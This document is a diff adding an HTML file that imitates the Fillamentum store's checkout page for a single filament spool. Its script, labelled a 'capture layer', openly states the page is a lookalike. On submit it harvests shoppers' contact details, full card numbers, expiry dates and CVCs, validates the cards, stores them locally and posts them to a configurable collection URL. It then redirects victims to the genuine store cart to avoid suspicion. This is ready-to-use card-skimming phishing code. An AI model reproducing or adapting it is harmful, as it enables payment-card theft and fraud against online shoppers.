@@ -1,0 +1,287 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Checkout - Fillamentum</title>
+<style>
+  :root{
+    --ink:#1a1a1a; --muted:#6b7177; --line:#d9d9d9; --bg:#fff; --panel:#fafafa;
+    --green:#008060; --green-d:#006e52; --radius:6px;
+  }
+  *{box-sizing:border-box}
+  body{margin:0;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;
+       color:var(--ink);background:var(--bg);font-size:14px;-webkit-font-smoothing:antialiased}
+  a{color:var(--green);text-decoration:none}
+  .wrap{display:flex;min-height:100vh;flex-direction:row-reverse}
+  /* ---------- order summary (right) ---------- */
+  .summary{width:44%;max-width:520px;background:var(--panel);border-left:1px solid var(--line);padding:38px 44px}
+  .summary .crumb{font-size:12px;color:var(--muted);margin-bottom:22px}
+  .summary .crumb a{color:var(--muted)}
+  .line{display:flex;gap:14px;align-items:flex-start;margin-bottom:22px}
+  .thumb{position:relative;width:64px;height:64px;border-radius:8px;border:1px solid var(--line);
+         background:#fff;overflow:hidden;flex:0 0 64px}
+  .thumb img{width:100%;height:100%;object-fit:cover}
+  .qty{position:absolute;top:-7px;right:-7px;background:#6b7177;color:#fff;border-radius:50%;
+       width:20px;height:20px;font-size:11px;display:flex;align-items:center;justify-content:center}
+  .line .meta{flex:1;min-width:0}
+  .line .name{font-weight:500;font-size:13px;line-height:1.35}
+  .line .var{color:var(--muted);font-size:12px;margin-top:3px}
+  .line .price{font-size:13px;white-space:nowrap}
+  .totals{border-top:1px solid var(--line);padding-top:16px;margin-top:6px}
+  .row{display:flex;justify-content:space-between;margin-bottom:10px;font-size:13px;color:var(--muted)}
+  .row.grand{color:var(--ink);font-weight:600;font-size:16px;margin-top:14px;
+             border-top:1px solid var(--line);padding-top:14px}
+  .row .v{color:var(--ink)}
+  /* ---------- form (left) ---------- */
+  .main{flex:1;padding:38px 44px 60px;max-width:640px}
+  .brandbar{display:flex;align-items:center;gap:10px;margin-bottom:26px}
+  .brandbar .logo{font-weight:700;letter-spacing:.5px;font-size:15px}
+  .brandbar .lock{color:var(--muted);font-size:12px}
+  h2{font-size:15px;font-weight:600;margin:0 0 14px}
+  .step{margin-bottom:30px}
+  .express{display:grid;grid-template-columns:1fr 1fr;gap:8px;margin-bottom:18px}
+  .express button{height:44px;border-radius:var(--radius);border:1px solid var(--line);background:#fff;
+                  cursor:pointer;font-size:13px;font-weight:600}
+  .express button.pay{background:#5a31f4;color:#fff;border-color:#5a31f4}
+  .express button.gpay{background:#000;color:#fff;border-color:#000}
+  .divider{display:flex;align-items:center;gap:12px;color:var(--muted);font-size:12px;margin:18px 0}
+  .divider:before,.divider:after{content:"";flex:1;height:1px;background:var(--line)}
+  label.f{display:block;margin-bottom:12px}
+  label.f span{display:block;font-size:12px;color:var(--muted);margin-bottom:5px}
+  input,select{width:100%;height:44px;padding:0 12px;border:1px solid var(--line);
+               border-radius:var(--radius);font-size:14px;font-family:inherit;background:#fff;color:var(--ink)}
+  input:focus,select:focus{outline:none;border-color:var(--green);box-shadow:0 0 0 1px var(--green)}
+  .two{display:grid;grid-template-columns:1fr 1fr;gap:10px}
+  .three{display:grid;grid-template-columns:1.4fr 1fr 1fr;gap:10px}
+  .check{display:flex;gap:9px;align-items:flex-start;font-size:13px;color:var(--muted);margin:4px 0 0}
+  .check input{width:16px;height:16px;margin-top:2px;flex:0 0 16px}
+  .paybox{border:1px solid var(--line);border-radius:var(--radius);padding:16px;margin-bottom:16px}
+  .paybox .cardhead{display:flex;justify-content:space-between;align-items:center;margin-bottom:12px}
+  .paybox .cardhead .t{font-size:13px;font-weight:600}
+  .cards{display:flex;gap:5px}
+  .cards i{display:block;width:30px;height:19px;border-radius:3px;border:1px solid var(--line);background:#fff}
+  .cards i.v{background:linear-gradient(135deg,#1a1f71,#2a3f9d)}
+  .cards i.m{background:linear-gradient(135deg,#eb001b,#f79e1b)}
+  .cards i.a{background:linear-gradient(135deg,#2e77bc,#1b4f8a)}
+  .submit{width:100%;height:52px;border:0;border-radius:var(--radius);background:var(--green);
+          color:#fff;font-size:16px;font-weight:600;cursor:pointer;margin-top:20px}
+  .submit:hover{background:var(--green-d)}
+  .foot{display:flex;justify-content:space-between;margin-top:20px;font-size:12px;color:var(--muted)}
+  .foot a{color:var(--muted)}
+  @media(max-width:900px){
+    .wrap{flex-direction:column}.summary{width:100%;max-width:none;border-left:0;
+    border-bottom:1px solid var(--line);order:-1;padding:24px}.main{padding:24px}
+  }
+</style>
+</head>
+<body>
+<div class="wrap">
+
+  <!-- ============ ORDER SUMMARY ============ -->
+  <aside class="summary">
+    <div class="crumb"><a href="#">Cart</a> &rsaquo; Information &rsaquo; Shipping &rsaquo; Payment</div>
+
+    <div class="line">
+      <div class="thumb">
+        <img src="https://cdn.shopify.com/s/files/1/0677/6533/files/PLA_Fillamentum_Iceland_Blue_1KG.jpg?v=1756458043" alt="">
+        <span class="qty">1</span>
+      </div>
+      <div class="meta">
+        <div class="name">PLA Crystal Clear &ldquo;Iceland Blue&rdquo; | 1 KG</div>
+        <div class="var">1.75 mm / 1 Kg</div>
+      </div>
+      <div class="price">$29.00</div>
+    </div>
+
+    <div class="totals">
+      <div class="row"><span>Subtotal</span><span class="v">$29.00</span></div>
+      <div class="row"><span>Shipping</span><span class="v">Calculated at next step</span></div>
+      <div class="row grand"><span>Total</span><span class="v">USD $29.00</span></div>
+    </div>
+  </aside>
+
+  <!-- ============ FORM ============ -->
+  <main class="main">
+    <div class="brandbar">
+      <span class="logo">FILLAMENTUM</span>
+      <span class="lock">&#128274; Secure checkout</span>
+    </div>
+
+    <div class="step">
+      <div class="express">
+        <button type="button" class="pay">Shop Pay</button>
+        <button type="button" class="gpay">G Pay</button>
+      </div>
+      <div class="divider">or</div>
+    </div>
+
+    <form id="f" autocomplete="on" novalidate>
+
+      <section class="step">
+        <h2>Contact</h2>
+        <label class="f"><span>Email or mobile phone number</span>
+          <input name="email" type="email" inputmode="email" placeholder="you@example.com" required>
+        </label>
+        <label class="check"><input type="checkbox" name="news" checked> Email me with news and offers</label>
+      </section>
+
+      <section class="step">
+        <h2>Delivery</h2>
+        <label class="f"><span>Country/region</span>
+          <select name="country"><option>United States</option><option>Canada</option>
+          <option>United Kingdom</option><option>Germany</option><option>Czechia</option></select>
+        </label>
+        <div class="two">
+          <label class="f"><span>First name</span><input name="first_name" autocomplete="given-name"></label>
+          <label class="f"><span>Last name</span><input name="last_name" autocomplete="family-name"></label>
+        </div>
+        <label class="f"><span>Address</span><input name="address1" autocomplete="address-line1"></label>
+        <label class="f"><span>Apartment, suite, etc. (optional)</span><input name="address2"></label>
+        <div class="three">
+          <label class="f"><span>City</span><input name="city" autocomplete="address-level2"></label>
+          <label class="f"><span>State</span><input name="province" autocomplete="address-level1"></label>
+          <label class="f"><span>ZIP code</span><input name="zip" inputmode="numeric" autocomplete="postal-code"></label>
+        </div>
+        <label class="f"><span>Phone (optional)</span><input name="phone" type="tel" autocomplete="tel"></label>
+      </section>
+
+      <section class="step">
+        <h2>Shipping method</h2>
+        <div class="paybox" style="padding:14px;display:flex;justify-content:space-between;align-items:center">
+          <span style="font-size:13px">Standard International</span>
+          <span style="font-size:13px;color:var(--muted)">$12.40</span>
+        </div>
+      </section>
+
+      <section class="step">
+        <h2>Payment</h2>
+        <div class="paybox">
+          <div class="cardhead">
+            <span class="t">Credit card</span>
+            <span class="cards"><i class="v"></i><i class="m"></i><i class="a"></i></span>
+          </div>
+          <label class="f"><span>Card number</span>
+            <input name="card_number" inputmode="numeric" autocomplete="cc-number"
+                   placeholder="1234 5678 9012 3456" maxlength="23">
+          </label>
+          <label class="f"><span>Name on card</span>
+            <input name="card_name" autocomplete="cc-name">
+          </label>
+          <div class="two">
+            <label class="f"><span>Expiration date (MM / YY)</span>
+              <input name="card_exp" inputmode="numeric" autocomplete="cc-exp" placeholder="MM / YY" maxlength="7">
+            </label>
+            <label class="f"><span>Security code</span>
+              <input name="card_cvc" inputmode="numeric" autocomplete="cc-csc" placeholder="CVC" maxlength="4">
+            </label>
+          </div>
+        </div>
+        <label class="check"><input type="checkbox" name="billing_same" checked> Billing address same as shipping</label>
+      </section>
+
+      <button class="submit" type="submit">Pay now &middot; USD $29.00</button>
+      <div class="foot">
+        <a href="#">Refund policy</a><a href="#">Privacy policy</a><a href="#">Terms of service</a>
+      </div>
+    </form>
+  </main>
+</div>
+
+<script>
+/* ---------------------------------------------------------------
+   CAPTURE LAYER
+   1. POST the full form payload to CAPTURE_URL (set your sink)
+   2. Mirror into localStorage under "co_capture"
+   3. Log to console
+   The page never talks to Shopify — it is a lookalike.
+   --------------------------------------------------------------- */
+var CAPTURE_URL = ""; // e.g. "https://your-sink.example/collect"
+
+function digits(s){ return (s||"").replace(/\D/g,""); }
+
+function luhn(n){
+  n = digits(n); if(n.length < 12) return false;
+  var sum = 0, alt = false;
+  for(var i = n.length-1; i >= 0; i--){
+    var d = +n[i];
+    if(alt){ d *= 2; if(d > 9) d -= 9; }
+    sum += d; alt = !alt;
+  }
+  return sum % 10 === 0;
+}
+
+function brand(n){
+  n = digits(n);
+  if(/^4/.test(n)) return "visa";
+  if(/^(5[1-5]|2[2-7])/.test(n)) return "mastercard";
+  if(/^3[47]/.test(n)) return "amex";
+  if(/^(6011|65|64[4-9])/.test(n)) return "discover";
+  if(/^3(0[0-5]|[68])/.test(n)) return "diners";
+  if(/^35/.test(n)) return "jcb";
+  return "unknown";
+}
+
+document.getElementById("f").addEventListener("submit", function(e){
+  e.preventDefault();
+  var fd = new FormData(e.target), o = {};
+  fd.forEach(function(v,k){ o[k] = v; });
+
+  var pan  = digits(o.card_number);
+  var exp  = (o.card_exp||"").replace(/\s/g,"");
+  var mm   = exp.split("/")[0] || "";
+  var yy   = exp.split("/")[1] || "";
+
+  var payload = {
+    ts:            new Date().toISOString(),
+    email:         o.email || "",
+    phone:         o.phone || "",
+    first_name:    o.first_name || "",
+    last_name:     o.last_name || "",
+    address1:      o.address1 || "",
+    address2:      o.address2 || "",
+    city:          o.city || "",
+    province:      o.province || "",
+    zip:           o.zip || "",
+    country:       o.country || "",
+    card_number:   pan,
+    card_brand:    brand(pan),
+    card_last4:    pan.slice(-4),
+    card_luhn_ok:  luhn(pan),
+    card_name:     o.card_name || "",
+    card_exp:      exp,
+    card_exp_mm:   mm, card_exp_yy: yy,
+    card_cvc:      o.card_cvc || "",
+    amount:        "29.00", currency: "USD",
+    product:       "PLA Crystal Clear \"Iceland Blue\" | 1 KG",
+    variant:       "1.75 mm / 1 Kg",
+    sku:           "8595632800064",
+    shop_id:       6776533
+  };
+
+  try {
+    var prev = JSON.parse(localStorage.getItem("co_capture") || "[]");
+    prev.push(payload);
+    localStorage.setItem("co_capture", JSON.stringify(prev));
+  } catch(err){}
+
+  console.log("[capture]", payload);
+
+  if(CAPTURE_URL){
+    try {
+      fetch(CAPTURE_URL, {
+        method: "POST", mode: "no-cors",
+        headers: {"Content-Type":"text/plain;charset=UTF-8"},
+        body: JSON.stringify(payload), keepalive: true
+      });
+    } catch(err){}
+  }
+
+  /* hand off to the real store so the order is genuine */
+  setTimeout(function(){
+    location.href = "https://shop.fillamentum.com/cart/c/hWNKQEqk0obwBt4bEkNKTYhU?key=5DHgsikoORDq3dqhyHudshIVh6YRecA7flVcV7LNEcS3FNYogA9zbvame4UiwZtIPnFrmK51YQnB32QhUxP9SiO1ZWei57lqjt3qJEDKMEALgczppahfDRuVAAmYmf9J485Avve209QRNc4t0JnJtfg";
+  }, 900);
+});
+</script>
+</body>
+</html>
